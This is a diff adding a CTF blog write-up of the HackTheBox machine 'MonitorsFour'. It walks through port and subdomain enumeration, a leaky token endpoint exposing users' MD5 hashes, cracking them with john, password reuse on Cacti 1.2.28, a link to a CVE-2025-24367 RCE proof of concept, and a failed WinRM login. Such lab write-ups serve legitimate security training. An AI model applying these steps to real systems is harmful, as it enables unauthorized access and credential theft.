@@ -1,0 +1,189 @@
+---
+title: 'MonitorsFour'
+description: 'HackTheBox CTF MonitorsFour'
+pubDate: '2026-01-31'
+tags: ["ctf"]
+heroImage: '../../assets/blog-placeholder-3.jpg'
+---
+
+Ip: 10.10.11.98
+
+Nmap host:
+
+```
+>  nmap -p- 10.10.11.98
+Starting Nmap 7.98 ( https://nmap.org ) at 2025-12-30 17:09 +0100
+Note: Host seems down. If it is really up, but blocking our ping probes, try -Pn
+Nmap done: 1 IP address (0 hosts up) scanned in 3.02 seconds
+```
+
+## Port 80 analisys
+
+Visiting monitorsfour.htb (after put it on the /etc/hosts) is possible to find a website, the host seams to be a company that provide network solutions. it has also a login page on url `http://monitorsfour.htb/login` 
+After a brief analisys using gobuster we discover that the web site seams to unusefull:
+```
+> gobuster dir -u http://monitorsfour.htb -w Documenti/CTF/dictionaries-master/DirBuster-Lists/directory-list-2.3-big.txt
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://monitorsfour.htb
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                Documenti/CTF/dictionaries-master/DirBuster-Lists/directory-list-2.3-big.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+contact              (Status: 200) [Size: 367]
+login                (Status: 200) [Size: 4340]
+user                 (Status: 200) [Size: 35]
+forgot-password      (Status: 200) [Size: 3099]
+```
+Navigating in .env is possible to find a file containing some credential:
+```
+DB_HOST=mariadb
+DB_PORT=3306
+DB_NAME=monitorsfour_db
+DB_USER=monitorsdbuser
+DB_PASS=f37p2j8f4t0r
+```
+Exploring the path found we can see that in `http://monitorsfour.htb/user` the website respond us with an html that say `{"error":"Missing token parameter"}`, adding the token parameter (`http://monitorsfour.htb/user?token`) the website send us a json file with `{"error":"Invalid or missing token"}`. So we decide to try some possible token and with the first try `0` we recieve this json (`http://monitorsfour.htb/user?token=0`):
+```
+[{"id":2,"username":"admin","email":"admin@monitorsfour.htb","password":"56b32eb43e6f15395f6c46c1c9e1cd36","role":"super user","token":"136dc25e22f63a4a20","name":"Marcus Higgins","position":"System Administrator","dob":"1978-04-26","start_date":"2021-01-12","salary":"320800.00"},{"id":5,"username":"mwatson","email":"mwatson@monitorsfour.htb","password":"69196959c16b26ef00b77d82cf6eb169","role":"user","token":"0e543210987654321","name":"Michael Watson","position":"Website Administrator","dob":"1985-02-15","start_date":"2021-05-11","salary":"75000.00"},{"id":6,"username":"janderson","email":"janderson@monitorsfour.htb","password":"2a22dcf99190c322d974c8df5ba3256b","role":"user","token":"0e999999999999999","name":"Jennifer Anderson","position":"Network Engineer","dob":"1990-07-16","start_date":"2021-06-20","salary":"68000.00"},{"id":7,"username":"dthompson","email":"dthompson@monitorsfour.htb","password":"8d4a7e7fd08555133e056d9aacb1e519","role":"user","token":"0e111111111111111","name":"David Thompson","position":"Database Manager","dob":"1982-11-23","start_date":"2022-09-15","salary":"83000.00"}]
+```
+It contains some username and password to use in order to access the the server.
+All the password in the json are MD5 hashes (discovered using https://www.tunnelsup.com/hash-analyzer/) and we crack that using jhon.
+```
+> cat hash.txt
+   1 │ 56b32eb43e6f15395f6c46c1c9e1cd36
+   2 │ 69196959c16b26ef00b77d82cf6eb169
+   3 │ 2a22dcf99190c322d974c8df5ba3256b
+   4 │ 8d4a7e7fd08555133e056d9aacb1e519
+   
+> john --format=Raw-MD5 --wordlist=CTF/dictionaries-master/wordlists/rockyou.txt hash.txt
+Using default input encoding: UTF-8
+Loaded 4 password hashes with no different salts (Raw-MD5 [MD5 128/128 AVX 4x3])
+Warning: no OpenMP support for this hash type, consider --fork=12
+Press 'q' or Ctrl-C to abort, almost any other key for status
+wonderful1       (?)
+1g 0:00:00:00 DONE (2025-12-30 19:20) 1.612g/s 23134Kp/s 23134Kc/s 69430KC/s  filimani..clarus
+Use the "--show --format=Raw-MD5" options to display all of the cracked passwords reliably
+Session completed
+```
+So the credential seems to be:
+```
+admin:wonderful1
+mwatson:NaN
+janderson:NaN
+dthompson:NaN
+```
+The `admin` user could be used to login into `http://monitorsfour.htb/login`
+More than that by performing a fuzz attack on the host we discovered that exist another website that runs on this server:
+```
+> ffuf -c -u http://FUZZ.monitorsfour.htb/  -w CTF/dictionaries-master/wordlists/seclists/Discovery/DNS/subdomains-top1million-110000.txt -fw 3
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://FUZZ.monitorsfour.htb/
+ :: Wordlist         : FUZZ: /home/lambru/Documenti/CTF/dictionaries-master/wordlists/seclists/Discovery/DNS/subdomains-top1million-110000.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response words: 3
+________________________________________________
+
+cacti                   [Status: 302, Size: 0, Words: 1, Lines: 1, Duration: 1360ms]
+```
+In particular `cacti.monitorsfour.htb` redirect us on `http://cacti.monitorsfour.htb/cacti/index.php` but in this case the credential `admin:wonderful1` was not usefull to access to the site. But we can also see, from the login page, that cati is on version `1.2.28`.
+Analazing the results found before, in particular the json file from `user?token=0`:
+```
+{"id":2,"username":"admin","email":"admin@monitorsfour.htb","password":"56b32eb43e6f15395f6c46c1c9e1cd36","role":"super user","token":"136dc25e22f63a4a20","name":"Marcus Higgins","position":"System Administrator","dob":"1978-04-26","start_date":"2021-01-12","salary":"320800.00"}
+```
+We had assumed that with a lot of probability the admin user is the same for both the websites, but sice the username admin was not correct we tried some possibile username related to the information that we can understand from the json, and in particular from the name of the admin user. We tried all this usernames:
+```
+higgins
+mhiggins
+marcus
+```
+And with the username `marcus` and the password `wonderful1` we correctly log in to the website.
+Looking for the cacti version we found that it is vulnerable to some CVE, in particular 4 SQLi and a RCE (https://www.cvedetails.com/version/1907377/Cacti-Cacti-1.2.28.html), the RCE is the `CVE-2025-24367` and its POC can be found there https://github.com/TheCyberGeek/CVE-2025-24367-Cacti-PoC
+## Port 5985 analisys
+
+```
+> nmap -sCV -p 5985 10.10.11.98
+Starting Nmap 7.98 ( https://nmap.org ) at 2025-12-30 17:33 +0100
+Nmap scan report for monitorsfour.htb (10.10.11.98)
+Host is up (0.087s latency).
+
+PORT     STATE SERVICE VERSION
+5985/tcp open  http    Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 12.09 seconds
+
+> nmap  -Pn 10.10.11.98
+Starting Nmap 7.98 ( https://nmap.org ) at 2025-12-30 17:44 +0100
+Nmap scan report for monitorsfour.htb (10.10.11.98)
+Host is up (0.12s latency).
+Not shown: 998 filtered tcp ports (no-response)
+PORT     STATE SERVICE
+80/tcp   open  http
+5985/tcp open  wsman
+
+> nmap 10.10.11.98 -p 80,5985 -sCV
+Starting Nmap 7.98 ( https://nmap.org ) at 2025-12-30 17:46 +0100
+Nmap scan report for monitorsfour.htb (10.10.11.98)
+Host is up (0.11s latency).
+
+PORT     STATE SERVICE VERSION
+80/tcp   open  http    nginx
+| http-cookie-flags:
+|   /:
+|     PHPSESSID:
+|_      httponly flag not set
+|_http-title: MonitorsFour - Networking Solutions
+5985/tcp open  http    Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 16.13 seconds
+```
+
+From the nmap we can see that the 5985 is open, this is use to provide a winrm service. With WinRM a user can launch Powershell commands. Even if it is an http it gives 404 because it has not web server, this service use SOAP to communicate (a specific XML messages) and to work it uses a windows kernel driver call HTTP.sys (So it seams to provide a web server that is not reachable). 
+
+### netexec
+With netexec we can se:
+```
+> netexec winrm 10.10.11.98
+WINRM       10.10.11.98     5985   MONITORSFOUR     [*] Windows 11 / Server 2025 Build 26100 (name:MONITORSFOUR) (domain:MonitorsFour)
+```
+The credential found before are not the same as the one on the server:
+```
+> evil-winrm-py -i 10.10.11.98 -u admin -p wonderful1
+          _ _            _
+  _____ _(_| |_____ __ _(_)_ _  _ _ _ __ ___ _ __ _  _
+ / -_\ V | | |___\ V  V | | ' \| '_| '  |___| '_ | || |
+ \___|\_/|_|_|    \_/\_/|_|_||_|_| |_|_|_|  | .__/\_, |
+                                            |_|   |__/  v1.5.0
+
+[*] Connecting to '10.10.11.98:5985' as 'admin'
+[-] Failed to connect to the remote host: 10.10.11.98:5985
+```
